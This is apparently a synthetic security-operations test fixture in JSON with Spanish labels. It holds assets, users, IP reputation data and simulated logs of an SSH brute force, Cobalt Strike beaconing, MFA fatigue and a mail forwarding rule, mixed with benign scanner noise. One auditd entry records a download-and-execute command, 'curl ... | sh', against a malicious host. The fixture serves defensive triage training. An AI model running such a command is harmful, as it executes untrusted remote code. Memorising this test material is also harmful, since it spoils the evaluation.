@@ -1,0 +1,1192 @@
+{
+ "assets": {
+  "web-01": {
+   "criticality": "high",
+   "owner": "plataforma",
+   "role": "servidor web público",
+   "os": "Ubuntu 24.04",
+   "ip": "10.10.1.21"
+  },
+  "db-01": {
+   "criticality": "critical",
+   "owner": "datos",
+   "role": "base de datos de clientes",
+   "os": "RHEL 9",
+   "ip": "10.10.2.5"
+  },
+  "dc-01": {
+   "criticality": "critical",
+   "owner": "ti",
+   "role": "controlador de dominio",
+   "os": "Windows Server 2025",
+   "ip": "10.10.0.2"
+  },
+  "build-07": {
+   "criticality": "medium",
+   "owner": "ingenieria",
+   "role": "agente de CI",
+   "os": "Ubuntu 24.04",
+   "ip": "10.10.3.7"
+  },
+  "lap-ana-01": {
+   "criticality": "low",
+   "owner": "finanzas",
+   "role": "laptop de usuario",
+   "os": "Windows 11",
+   "ip": "10.30.4.17"
+  }
+ },
+ "users": {
+  "ana.lopez": {
+   "privileged": false,
+   "vip": false,
+   "department": "finanzas",
+   "mfa": true
+  },
+  "carlos.ruiz": {
+   "privileged": false,
+   "vip": false,
+   "department": "finanzas",
+   "mfa": true
+  },
+  "deploy": {
+   "privileged": true,
+   "vip": false,
+   "department": "plataforma",
+   "mfa": false,
+   "service_account": true
+  },
+  "admin.ops": {
+   "privileged": true,
+   "vip": false,
+   "department": "ti",
+   "mfa": true
+  },
+  "direccion.general": {
+   "privileged": false,
+   "vip": true,
+   "department": "direccion",
+   "mfa": true
+  }
+ },
+ "ip_intel": {
+  "203.0.113.45": {
+   "reputation": "malicious",
+   "score": 95,
+   "tags": [
+    "ssh-bruteforce",
+    "botnet"
+   ],
+   "asn": "AS64500 Example Hosting",
+   "country": "NL",
+   "first_seen": "2026-10-02"
+  },
+  "198.51.100.23": {
+   "reputation": "malicious",
+   "score": 92,
+   "tags": [
+    "cobalt-strike",
+    "c2"
+   ],
+   "asn": "AS64501 Bulletproof Ltd",
+   "country": "RU",
+   "first_seen": "2026-11-20"
+  },
+  "185.220.101.1": {
+   "reputation": "malicious",
+   "score": 80,
+   "tags": [
+    "tor-exit"
+   ],
+   "asn": "AS64502 Tor Relay",
+   "country": "DE",
+   "first_seen": "2024-01-10"
+  },
+  "189.203.10.4": {
+   "reputation": "benign",
+   "score": 5,
+   "tags": [
+    "isp-residential"
+   ],
+   "asn": "AS8151 Uninet",
+   "country": "MX",
+   "first_seen": "2019-05-01"
+  },
+  "192.0.2.10": {
+   "reputation": "suspicious",
+   "score": 55,
+   "tags": [
+    "vpn"
+   ],
+   "asn": "AS64503 VPN Co",
+   "country": "US",
+   "first_seen": "2025-03-14"
+  }
+ },
+ "allowlist": {
+  "ips": [
+   "10.20.0.5",
+   "8.8.8.8",
+   "1.1.1.1"
+  ],
+  "notes": {
+   "10.20.0.5": "escáner de vulnerabilidades interno (Nessus), lunes 03:00 UTC"
+  }
+ },
+ "alert_history": {
+  "203.0.113.45": [
+   {
+    "date": "2026-11-28",
+    "rule": "SSH brute force",
+    "outcome": "bloqueada 24h"
+   },
+   {
+    "date": "2026-11-03",
+    "rule": "SSH brute force",
+    "outcome": "cerrada sin acción"
+   }
+  ],
+  "10.20.0.5": [
+   {
+    "date": "2026-12-02",
+    "rule": "Port scan interno",
+    "outcome": "falso positivo: escáner autorizado"
+   },
+   {
+    "date": "2026-11-25",
+    "rule": "Port scan interno",
+    "outcome": "falso positivo: escáner autorizado"
+   }
+  ],
+  "ana.lopez": [],
+  "lap-ana-01": [
+   {
+    "date": "2026-08-14",
+    "rule": "PUA detectado",
+    "outcome": "limpiado"
+   }
+  ]
+ },
+ "logs": [
+  {
+   "ts": "2026-12-09T03:00:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:00:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:00:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:00:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:00:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:00:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:01:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:01:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:01:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:01:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:01:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:01:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:02:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:02:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:02:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:02:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:02:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:02:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:03:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:03:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:03:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:03:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:03:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:03:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:04:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:04:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:04:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:04:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:04:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:04:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:05:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:05:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:05:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:05:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:05:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:05:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:06:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:06:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:06:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:06:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:06:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:06:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:07:00Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:07:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:07:20Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "root",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:07:30Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "admin",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:07:40Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:07:50Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "ubuntu",
+   "src_ip": "203.0.113.45",
+   "event": "auth_failure",
+   "outcome": "failure",
+   "detail": "Failed password"
+  },
+  {
+   "ts": "2026-12-09T03:08:10Z",
+   "source": "sshd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": "203.0.113.45",
+   "event": "auth_success",
+   "outcome": "success",
+   "detail": "Accepted password for deploy"
+  },
+  {
+   "ts": "2026-12-09T03:08:50Z",
+   "source": "auditd",
+   "host": "web-01",
+   "user": "deploy",
+   "src_ip": null,
+   "event": "process_start",
+   "outcome": "success",
+   "detail": "curl -s http://198.51.100.23/x.sh | sh"
+  },
+  {
+   "ts": "2026-12-09T03:00:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:05:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:10:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:15:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:20:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:25:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:30:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:35:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:40:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:45:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:50:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:55:01Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "net_connect",
+   "outcome": "success",
+   "detail": "beacon to 198.51.100.23:443 every 300s (svchost-update.exe)"
+  },
+  {
+   "ts": "2026-12-09T03:02:00Z",
+   "source": "edr",
+   "host": "lap-ana-01",
+   "user": "carlos.ruiz",
+   "src_ip": "10.30.4.17",
+   "event": "malware_detected",
+   "outcome": "blocked_partial",
+   "detail": "Trojan:Win64/CobaltStrike.B quarantined 1 of 2 files"
+  },
+  {
+   "ts": "2026-12-09T03:30:00Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "189.203.10.4",
+   "event": "login",
+   "outcome": "success",
+   "detail": "Login CDMX, MX (device known)"
+  },
+  {
+   "ts": "2026-12-09T03:36:00Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mfa_push",
+   "outcome": "denied",
+   "detail": "MFA push from Frankfurt, DE"
+  },
+  {
+   "ts": "2026-12-09T03:36:20Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mfa_push",
+   "outcome": "denied",
+   "detail": "MFA push from Frankfurt, DE"
+  },
+  {
+   "ts": "2026-12-09T03:36:40Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mfa_push",
+   "outcome": "denied",
+   "detail": "MFA push from Frankfurt, DE"
+  },
+  {
+   "ts": "2026-12-09T03:37:00Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mfa_push",
+   "outcome": "denied",
+   "detail": "MFA push from Frankfurt, DE"
+  },
+  {
+   "ts": "2026-12-09T03:37:20Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mfa_push",
+   "outcome": "denied",
+   "detail": "MFA push from Frankfurt, DE"
+  },
+  {
+   "ts": "2026-12-09T03:37:40Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mfa_push",
+   "outcome": "approved",
+   "detail": "MFA push from Frankfurt, DE"
+  },
+  {
+   "ts": "2026-12-09T03:38:00Z",
+   "source": "idp",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "login",
+   "outcome": "success",
+   "detail": "Login Frankfurt, DE (new device)"
+  },
+  {
+   "ts": "2026-12-09T03:40:00Z",
+   "source": "m365",
+   "host": null,
+   "user": "ana.lopez",
+   "src_ip": "185.220.101.1",
+   "event": "mail_rule_created",
+   "outcome": "success",
+   "detail": "Inbox rule: forward *factura* to external address"
+  },
+  {
+   "ts": "2026-12-09T03:50:00Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:02Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:04Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:06Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:08Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:10Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:12Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:14Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:16Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:18Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:20Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:22Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:24Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:26Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:28Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:30Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:32Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:34Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:36Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:38Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:40Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:42Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:44Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:46Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:48Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:50Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:52Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:54Z",
+   "source": "ids",
+   "host": "web-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:56Z",
+   "source": "ids",
+   "host": "db-01",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  },
+  {
+   "ts": "2026-12-09T03:50:58Z",
+   "source": "ids",
+   "host": "build-07",
+   "user": null,
+   "src_ip": "10.20.0.5",
+   "event": "port_scan",
+   "outcome": "info",
+   "detail": "Nessus scan (scheduled weekly job)"
+  }
+ ]
+}
